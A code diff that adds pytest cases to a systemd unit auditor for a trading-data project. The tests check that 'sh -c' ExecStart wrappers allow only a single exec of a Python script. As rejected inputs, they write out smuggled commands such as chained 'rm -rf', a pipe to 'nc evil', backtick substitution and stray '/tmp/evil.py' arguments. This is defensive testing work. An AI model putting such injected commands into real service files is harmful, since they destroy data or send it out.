@@ -134,6 +134,174 @@ def test_shell_c_without_exec_rejected():
     assert any("exec" in p for p in report.problems), report.problems
 
 
+def _unit_with_exec(exec_start):
+    return f"""\
+[Unit]
+Description=fake unit for ExecStart form test
+
+[Service]
+Type=oneshot
+Environment=REPO=/home/ubuntu/code/trade-data
+Environment=GIT_REPO=/home/ubuntu/code/trade-data-signal
+ExecStart={exec_start}
+"""
+
+
+def test_shell_c_env_prefix_passes():
+    """`/usr/bin/env KEY=V /bin/sh -c '...'`:剥壳后内层合法 ⇒ PASS(前缀只允许 env 赋值)。"""
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/usr/bin/env LANG=C /bin/sh -c "
+            "'exec /home/ubuntu/code/trade-data/.venv/bin/python scripts/ops_monitor.py --once'"
+        ),
+    )
+    assert report.ok, report.problems
+
+
+def test_shell_c_env_prefix_non_assign_fails():
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/usr/bin/env -i /bin/sh -c "
+            "'exec /home/ubuntu/code/trade-data/.venv/bin/python scripts/ops_monitor.py --once'"
+        ),
+    )
+    assert not report.ok
+    assert any("KEY=VALUE" in p for p in report.problems), report.problems
+
+
+def test_shell_c_other_wrapper_prefix_fails():
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/usr/bin/nice /bin/sh -c "
+            "'exec /home/ubuntu/code/trade-data/.venv/bin/python scripts/ops_monitor.py --once'"
+        ),
+    )
+    assert not report.ok
+    assert any("/usr/bin/env" in p for p in report.problems), report.problems
+
+
+def test_shell_c_short_option_cluster_passes():
+    """`sh -ec` 短选项簇也要剥壳(复审实测旁路形态之一)。"""
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/bin/sh -ec 'exec /home/ubuntu/code/trade-data/.venv/bin/python "
+            "scripts/ops_monitor.py --once'"
+        ),
+    )
+    assert report.ok, report.problems
+
+
+def test_shell_c_extra_argv_fails():
+    """`sh -c '...' argv0` / 尾随 `.py` 参数都不得借「顶层 token 以 .py 结尾」混过。"""
+    for extra in (" sh", " /tmp/evil.py"):
+        report = cur.audit_unit(
+            "trade-fake-shellc.service",
+            _unit_with_exec(
+                "/bin/sh -c 'exec /home/ubuntu/code/trade-data/.venv/bin/python "
+                "scripts/ops_monitor.py --once'" + extra
+            ),
+        )
+        assert not report.ok, extra
+        assert any("额外参数" in p for p in report.problems), (extra, report.problems)
+
+
+def test_shell_c_control_operators_fail():
+    """内层 `; & && || | > <` 一律拒绝(只允许一条简单命令)。"""
+    bad_inners = [
+        "exec /h/.venv/bin/python scripts/ops_monitor.py; rm -rf /tmp/x",
+        "exec /h/.venv/bin/python scripts/ops_monitor.py & rm -rf /tmp/x",
+        "exec /h/.venv/bin/python scripts/ops_monitor.py && rm -rf /tmp/x",
+        "exec /h/.venv/bin/python scripts/ops_monitor.py || rm -rf /tmp/x",
+        "exec /h/.venv/bin/python scripts/ops_monitor.py | nc evil 1",
+        "exec /h/.venv/bin/python scripts/ops_monitor.py > /tmp/out",
+        "exec /h/.venv/bin/python scripts/ops_monitor.py < /tmp/in",
+    ]
+    for inner in bad_inners:
+        report = cur.audit_unit(
+            "trade-fake-shellc.service", _unit_with_exec(f"/bin/sh -c '{inner}'")
+        )
+        assert not report.ok, inner
+        assert any("控制符" in p for p in report.problems), (inner, report.problems)
+
+    # 换行:systemd 单行指令里原始换行不可达,直接对剥壳函数验证(命中控制符)
+    _, _, problems = cur._classify_shell_c(
+        "exec /h/.venv/bin/python scripts/ops_monitor.py\nrm -rf /tmp/x"
+    )
+    assert any("控制符" in p for p in problems), problems
+
+
+def test_shell_c_command_substitution_still_passes():
+    """真实 reconcile 依赖 `$(date +%Y%m%d)`:命令替换允许,但不能因此跳过其余校验。"""
+    good = _unit_with_exec(
+        "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py "
+        "--date $(date +%Y%m%d) --force'"
+    )
+    assert cur.audit_unit("trade-fake-shellc.service", good).ok
+    # 同一表达式再夹一条控制符 ⇒ 仍必须红(替换不吞掉后续扫描)
+    bad = _unit_with_exec(
+        "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py "
+        "--date $(date +%Y%m%d) && rm -rf /tmp/x'"
+    )
+    assert not cur.audit_unit("trade-fake-shellc.service", bad).ok
+
+
+def test_shell_c_backtick_substitution_fails():
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py `rm -rf /tmp/x`'"
+        ),
+    )
+    assert not report.ok
+    assert any("命令替换" in p for p in report.problems), report.problems
+
+
+def test_shell_c_nested_shell_fails():
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/bin/sh -c \"sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py'\""
+        ),
+    )
+    assert not report.ok
+    assert any("exec" in p for p in report.problems), report.problems
+
+
+def test_shell_c_empty_or_missing_inner_fails():
+    for exec_start in ("/bin/sh -c ''", "/bin/sh -c", "/bin/sh -c '   '"):
+        report = cur.audit_unit(
+            "trade-fake-shellc.service", _unit_with_exec(exec_start)
+        )
+        assert not report.ok, exec_start
+        assert any("为空" in p or "缺少内层" in p for p in report.problems), (exec_start, report.problems)
+
+
+def test_shell_c_multiple_scripts_fails():
+    report = cur.audit_unit(
+        "trade-fake-shellc.service",
+        _unit_with_exec(
+            "/bin/sh -c 'exec /h/.venv/bin/python scripts/ops_monitor.py /tmp/x.py'"
+        ),
+    )
+    assert not report.ok
+    assert any("多个" in p or "脚本" in p for p in report.problems), report.problems
+
+
+def test_non_shell_py_token_does_not_pass():
+    """非 shell 形态不再「扫到某个 .py token 就算数」(`/usr/bin/echo x.py` 必须红)。"""
+    for exec_start in (
+        "/usr/bin/echo /tmp/evil.py",
+        "/usr/bin/env /tmp/evil.py",
+        "/usr/bin/python3 -c 'print(1)'",
+    ):
+        report = cur.audit_unit("trade-fake.service", _unit_with_exec(exec_start))
+        assert not report.ok, exec_start
+
+
 def test_cloud_snapshot_units_all_pass(tmp_path):
     """云上快照 txt(静态文件)拆成 fake unit 目录 → 全部 PASS(2026-12-04 实测 51/51)。"""
     snapshot = REPO / "docs" / "deploy" / "systemd-units-cloud-snapshot.txt"
